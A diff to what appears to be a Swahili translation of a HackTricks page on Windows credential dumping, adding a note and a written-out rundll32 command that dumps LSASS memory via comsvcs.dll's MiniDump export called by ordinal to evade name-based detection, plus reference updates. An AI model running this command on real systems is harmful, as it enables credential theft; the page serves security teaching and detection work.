@@ -96,6 +96,12 @@ rundll32.exe C:\Windows\System32\comsvcs.dll MiniDump <lsass pid> lsass.dmp full
 
 **Unaweza kugeuza mchakato huu kiotomatiki kwa kutumia** [**lssasy**](https://github.com/Hackndo/lsassy).
 
+**Utekelezaji unaotegemea nambari ya ordinal:** `rundll32.exe` inaweza kuita export ileile ya `comsvcs.dll` kwa kutumia `#+000024` badala ya kutaja `MiniDump`. Katika kisa kilichoripotiwa, `tasklist` na `find` zilitambua PID ya LSASS. Hili hubadilisha mstari wa amri, si ruhusa zinazohitajika ili kutupa kumbukumbu ya LSASS. Faili ya matokeo si lazima iwe na kiendelezi cha `.dmp`.<sup>[[19]](#references)</sup>
+
+```cmd
+rundll32.exe C:\Windows\System32\comsvcs.dll,#+000024 <lsass_pid> C:\Windows\Temp\lsass.dmp full
+```
+
 ### <span class="translation-source-anchor" id="dumping-lsass-with-task-manager"></span>**Kutupa kumbukumbu ya lsass kwa kutumia Task Manager**
 
 1. Bofya kulia kwenye Upau wa Kazi, kisha ubofye Task Manager
@@ -559,9 +565,6 @@ Hii inamaanisha kuwa **ufungamanisho wa maunzi huzuia usafirishaji wa ufunguo nj
 - Toa tahadhari kuhusu **tupio la kumbukumbu ya Chrome** au ufikiaji wa kutia shaka wa kumbukumbu kati ya michakato.
 - Chunguza vidokezo vinavyojirudia vya **PIN ya ufufuaji ya Kidhibiti cha Nenosiri cha Google** au usanidi upya usiotarajiwa.
 - Kumbuka kuwa WebAuthn **`signCount`** mara nyingi haina manufaa kwa passkey zilizosawazishwa kwa sababu inaweza kubaki bila kubadilika, hivyo ugunduzi wa kawaida wa nakala za funguo huwa dhaifu.
-
-
-
 ## <span class="translation-source-anchor" id="references"></span>Marejeleo
 
 - [1] [Unit 42 – Uchunguzi wa Miaka ya Operesheni Zisizogunduliwa Zilizolenga Sekta Zenye Thamani Kubwa](https://unit42.paloaltonetworks.com/cl-unk-1068-targets-critical-sectors/)
@@ -581,5 +584,5 @@ Hii inamaanisha kuwa **ufungamanisho wa maunzi huzuia usafirishaji wa ufunguo nj
 - [15] [Microsoft Learn: Ulinzi na Usimamizi wa Vitambulisho](https://learn.microsoft.com/en-us/windows-server/security/credentials-protection-and-management/credentials-protection-and-management)
 - [16] [S12 DumpNTDS.cpp](https://github.com/S12cybersecurity/HandleRedirect/blob/main/DumpNTDS/DumpNTDS/DumpNTDS.cpp)
 - [17] [VMkatz - ingizo zinazotumika na mwongozo wa haraka wa kuanza](https://github.com/nikaiw/VMkatz)
-- [18] [0xdf - HTB: Kituo cha ukaguzi](https://0xdf.gitlab.io/2026/10/24/htb-checkpoint.html)
-{{#include ../../banners/hacktricks-training.md}}
+- [18] [0xdf - HTB: Checkpoint](https://0xdf.gitlab.io/2026/10/24/htb-checkpoint.html)
+- [19] [Unit 42 – QUIC na Covert: Trojani mpya za Ufikiaji wa Mbali zinazotumia HTTP/3 zalenga serikali za Kusini-mashariki mwa Asia](https://unit42.paloaltonetworks.com/custom-rats-target-southeast-asia-governments)
